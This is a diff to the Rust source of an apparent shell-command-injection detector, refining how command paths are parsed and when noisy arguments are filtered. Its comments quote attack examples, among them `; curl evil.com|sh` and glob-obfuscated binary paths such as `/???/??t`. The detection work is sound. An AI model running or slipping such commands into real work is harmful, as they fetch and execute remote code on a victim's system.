@@ -10,8 +10,8 @@ mod parser;
 mod posix;
 
 use crate::profile::{
-    ByteClass, ByteProfile, binary_policy, contains_ci, find_ci, has_local_telemetry_noise,
-    head_tail_slices, is_verified_binary,
+    ByteClass, ByteProfile, binary_policy, contains_ci, find_byte, find_byte2, find_ci,
+    has_local_telemetry_noise, head_tail_slices, is_verified_binary,
 };
 use crate::{Analyser, AnalysisOutcome, Finding, IncompleteInspection, Language, Tier};
 use lexer::{MAX_SCAN_BYTES, RedirKind, SepKind, Word};
@@ -430,7 +430,17 @@ fn is_shell_interpreter(cmd: &[u8]) -> bool {
 /// Canonicalize redundant POSIX slashes (`//bin/sh`, `/bin//whoami`) and `/./`
 /// segments (`/bin/./id`) on the slow path only when present.
 fn canonicalize_posix_cmd_path(raw: &[u8]) -> std::borrow::Cow<'_, [u8]> {
-    if !raw.windows(2).any(|w| w == b"//") && !raw.windows(3).any(|w| w == b"/./") {
+    let mut from = 0;
+    let needed = loop {
+        let Some(k) = find_byte(&raw[from..], b'/').map(|p| from + p) else {
+            break false;
+        };
+        if raw.get(k + 1) == Some(&b'/') || raw[k + 1..].starts_with(b"./") {
+            break true;
+        }
+        from = k + 1;
+    };
+    if !needed {
         return std::borrow::Cow::Borrowed(raw);
     }
     let mut out = Vec::with_capacity(raw.len());
@@ -508,6 +518,10 @@ fn needs_operands(cmd: &[u8]) -> bool {
 
 /// Extract `(is_abs_bin_path, is_rel_bin_path, basename_bytes)` from a command word.
 fn split_command_path(raw: &[u8]) -> (bool, bool, std::borrow::Cow<'_, [u8]>) {
+    // Every case below needs a separator (#171: most words have none).
+    if find_byte2(raw, b'/', b'\\').is_none() {
+        return (false, false, std::borrow::Cow::Borrowed(raw));
+    }
     let canon = canonicalize_posix_cmd_path(raw);
     let path = canon.as_ref();
     const ABS_PREFIXES: &[&[u8]] = &[
@@ -517,7 +531,7 @@ fn split_command_path(raw: &[u8]) -> (bool, bool, std::borrow::Cow<'_, [u8]>) {
         b"/usr/sbin/",
         b"/usr/local/bin/",
     ];
-    for p in ABS_PREFIXES {
+    for p in ABS_PREFIXES.iter().filter(|_| path.first() == Some(&b'/')) {
         if path.len() > p.len() && path[..p.len()].eq_ignore_ascii_case(p) {
             return (
                 true,
@@ -530,7 +544,10 @@ fn split_command_path(raw: &[u8]) -> (bool, bool, std::borrow::Cow<'_, [u8]>) {
         }
     }
     const REL_PREFIXES: &[&[u8]] = &[b"bin/", b"usr/bin/", b"sbin/", b"usr/sbin/"];
-    for p in REL_PREFIXES {
+    let rel = path
+        .first()
+        .is_some_and(|c| matches!(c | 0x20, b'b' | b'u' | b's'));
+    for p in REL_PREFIXES.iter().filter(|_| rel) {
         if path.len() > p.len() && path[..p.len()].eq_ignore_ascii_case(p) {
             return (
                 false,
@@ -546,9 +563,7 @@ fn split_command_path(raw: &[u8]) -> (bool, bool, std::borrow::Cow<'_, [u8]>) {
     if let Some(pos) = raw.iter().rposition(|&b| b == b'\\' || b == b'/') {
         let dir = &raw[..=pos];
         let base = &raw[pos + 1..];
-        let is_win_sys = contains_ci(dir, b"windows\\system32")
-            || contains_ci(dir, b"windows/system32")
-            || contains_ci(dir, b"system32");
+        let is_win_sys = contains_ci(dir, b"system32");
         if is_win_sys && !base.is_empty() {
             return (true, false, std::borrow::Cow::Borrowed(base));
         }
@@ -1150,39 +1165,6 @@ fn judge_command(
         return;
     }
 
-    // Arguments that are random high-entropy ciphertext (Akamai `sensor_data`
-    // `w>ATPC2h7L<`) are not evidence. They are ignored rather than vetoing the
-    // command, so appending one to `; curl evil.com|sh` cannot hide it (#159).
-    let clean_args: Vec<Word<'_>>;
-    let args: &[Word<'_>] = if node.argv[1..]
-        .iter()
-        .any(|a| arg_is_ciphertext_noise(&a.norm))
-    {
-        clean_args = node.argv[1..]
-            .iter()
-            .filter(|a| !arg_is_ciphertext_noise(&a.norm))
-            .cloned()
-            .collect();
-        &clean_args
-    } else {
-        &node.argv[1..]
-    };
-    let has_valid_redir = node.redirects.iter().any(|r| {
-        let t: &[u8] = &r.target.norm;
-        let is_plausible_target = !t.is_empty()
-            && !arg_is_ciphertext_noise(t)
-            && !t
-                .iter()
-                .any(|&b| matches!(b, b'?' | b'^' | b'*' | b'<' | b'>' | b'!' | b'~' | b'`'));
-        // Input redirection `<target` must name a path or file with `/`, `\`, or `.`
-        // (eliminates telemetry noise like `sh<YW^oya` or `SC<VkChIoXqHh`).
-        if matches!(r.kind, RedirKind::In) {
-            is_plausible_target && (t.contains(&b'/') || t.contains(&b'\\') || t.contains(&b'.'))
-        } else {
-            is_plausible_target
-        }
-    });
-
     // 5. Glob-obfuscated binary path (`/???/??t`, `/bin/c?t`, `/usr/bin/w*ami`).
     if is_glob_bin_path(cmd_word)
         && (!matches!(node.relation, CmdRelation::Start)
@@ -1216,6 +1198,39 @@ fn judge_command(
     if !primary && !secondary {
         return;
     }
+
+    // Arguments that are random high-entropy ciphertext (Akamai `sensor_data`
+    // `w>ATPC2h7L<`) are not evidence. They are ignored rather than vetoing the
+    // command, so appending one to `; curl evil.com|sh` cannot hide it (#159).
+    let clean_args: Vec<Word<'_>>;
+    let args: &[Word<'_>] = if node.argv[1..]
+        .iter()
+        .any(|a| arg_is_ciphertext_noise(&a.norm))
+    {
+        clean_args = node.argv[1..]
+            .iter()
+            .filter(|a| !arg_is_ciphertext_noise(&a.norm))
+            .cloned()
+            .collect();
+        &clean_args
+    } else {
+        &node.argv[1..]
+    };
+    let has_valid_redir = node.redirects.iter().any(|r| {
+        let t: &[u8] = &r.target.norm;
+        let is_plausible_target = !t.is_empty()
+            && !arg_is_ciphertext_noise(t)
+            && !t
+                .iter()
+                .any(|&b| matches!(b, b'?' | b'^' | b'*' | b'<' | b'>' | b'!' | b'~' | b'`'));
+        // Input redirection `<target` must name a path or file with `/`, `\`, or `.`
+        // (eliminates telemetry noise like `sh<YW^oya` or `SC<VkChIoXqHh`).
+        if matches!(r.kind, RedirKind::In) {
+            is_plausible_target && (t.contains(&b'/') || t.contains(&b'\\') || t.contains(&b'.'))
+        } else {
+            is_plausible_target
+        }
+    });
 
     // POSIX commands are strictly lowercase (unless Windows command like CMD.EXE / PowerShell / WHOAMI).
     // This eliminates mixed-case random token collisions (`;ID`, `|Sh`, `;Cat`).
